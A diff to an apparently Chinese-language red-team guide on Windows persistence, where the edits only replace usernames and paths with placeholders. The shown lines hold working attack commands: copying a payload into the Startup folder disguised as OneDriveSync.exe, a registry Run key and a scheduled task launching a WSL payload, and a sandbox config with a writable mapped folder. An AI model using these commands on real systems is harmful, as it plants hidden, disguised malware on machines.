@@ -379,7 +379,7 @@ Get-WmiObject -Namespace "root\subscription" -Class __FilterToConsumerBinding | 
 **位置**：
 ```
 # 当前用户启动文件夹
-C:\Users\<Username>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
+C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup
 
 # 所有用户启动文件夹（需要管理员权限）
 C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup
@@ -388,7 +388,7 @@ C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup
 **实战命令**：
 ```powershell
 # === 复制 payload 到启动文件夹 ===
-copy C:\Windows\Temp\payload.exe "C:\Users\$env:USERNAME\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\OneDriveSync.exe"
+copy C:\Windows\Temp\payload.exe "C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\OneDriveSync.exe"
 
 # === 创建快捷方式（可自定义图标、参数） ===
 $WshShell = New-Object -ComObject WScript.Shell
@@ -830,7 +830,7 @@ schtasks /create /tn "WSLPersistence" /tr "wsl -e /bin/bash -c '/mnt/c/Windows/T
 # === WSL 文件系统互操作持久化 ===
 # Windows 可执行文件放在 WSL 文件系统中，通过 \\wsl$\ 路径访问
 # 注册表 Run 键引用 WSL 路径
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WSLHelper" /t REG_SZ /d "wsl.exe -e /home/user/payload" /f
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WSLHelper" /t REG_SZ /d "wsl.exe -e <WORKDIR>/payload" /f
 
 # === WSL 网络桥接 C2 ===
 # WSL 有独立的网络栈，可建立反向连接
@@ -878,7 +878,7 @@ Windows Sandbox 是 Windows 11 的隔离沙箱，但其配置文件（.wsb）可
   <MappedFolders>
     <MappedFolder>
       <HostFolder>C:\Windows\Temp</HostFolder>
-      <SandboxFolder>C:\Users\WDAGUtilityAccount\Desktop\shared</SandboxFolder>
+      <SandboxFolder>C:\Users\<USER>\Desktop\shared</SandboxFolder>
       <ReadOnly>false</ReadOnly>
     </MappedFolder>
   </MappedFolders>
